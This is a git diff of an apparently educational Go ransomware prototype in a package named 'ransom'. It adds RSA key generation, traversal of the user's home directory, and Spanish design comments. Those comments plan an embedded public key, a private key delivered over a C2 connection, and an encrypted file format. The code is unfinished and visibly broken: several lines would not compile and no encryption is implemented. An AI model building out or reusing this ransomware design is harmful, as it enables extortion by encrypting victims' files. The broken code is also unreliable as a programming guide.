@@ -1,9 +1,13 @@
 package ransom
 
 import (
+	"crypto/rand"
+	"crypto/rsa"
+	"crypto/x509"
 	"fmt"
 	"os"
 	"os/user"
+	"stockholm/internal/utils"
 )
 
 var Extensions = []string{
@@ -25,6 +29,7 @@ var Extensions = []string{
 /* la movida:
 generamos localmente el par de claves
 la publica la guardamos, .dockerignore para la privada, .gitignore para las dos (regla en makefile)
+// no, publica embebida, privada por conexion c2
 
 de alguna forma hemos de poder cargar en memoria la clave publica en la ejecucion
 cuando lo hagamos: obtenemos home user:
@@ -40,14 +45,34 @@ dir -> go(checkea file), si file es un dir pusheamos a cola, si no, procesa y pr
 gopapa espera mediante canal al fin del parseo del directorio, y despues de forma recursiva lanzamos para cada dir
 
 (go Dir() -> { go File() }) ??
-
-
 */
 
-func Crypt() {
-	u, err := user.Current()
+// generate private key
+func genKeyPairs() ([]byte, error) {
+	privateKey, err := rsa.GenerateKey(rand.Reader, 2048)
+	if err != nil {
+		return nil, err
+	}
+	der := x509.MarshalPKCS1PrivateKey(privateKey)
 	if err != nil {
 
+	}
+	publicKey := privateKey.Public()
+	ewe := x509.MarshalPKCS1PublicKey(publicKey)
+
+	// extraer la clave publica original ?? Se exporta en utils, cabeza
+}
+
+// func encryptFile: abrir archivo, comprobar, concat ["STOCKHOLM" + "len" + "encryptedKey" + "content"]
+
+//func listenForPKey() {
+//
+//}
+
+func Crypt() error {
+	u, err := user.Current()
+	if err != nil {
+		return
 	}
 	uid := u.Uid
 	gid := u.Gid
@@ -55,10 +80,34 @@ func Crypt() {
 	name := u.Name
 	homeDir := u.HomeDir
 	fmt.Printf("User data:\nuid %s\ngid: %s\nusername: %s\nname: %s\nhome:  %s\n", uid, gid, username, name, homeDir)
+	if homeDir == "" {
+		homeDir, err = utils.GetCurrentUserHome()
+		if err != nil {
+			return err
+		}
+	}
+	// prototyping ...
+	// - cuidado con enlaces simbolicos
+		dir := []
+		files := []
+	test := false
+	for !test {
+		tmpFiles, err := os.ReadDir(curDir)
+		for _, dir := range tmpFiles {
+			if dir.IsDir() {
+				dir.append(dir.Name())
+			}
+			if dir.Type().Type() {
 
-	files, _ := os.ReadDir()
+			}
+
+		}
+
+	}
+	//files, _ := os.ReadDir(homeDir)
 }
 
 func Reverse(r string) {
+	// vamos a simular c2 (listen & read pkey)
 
 }
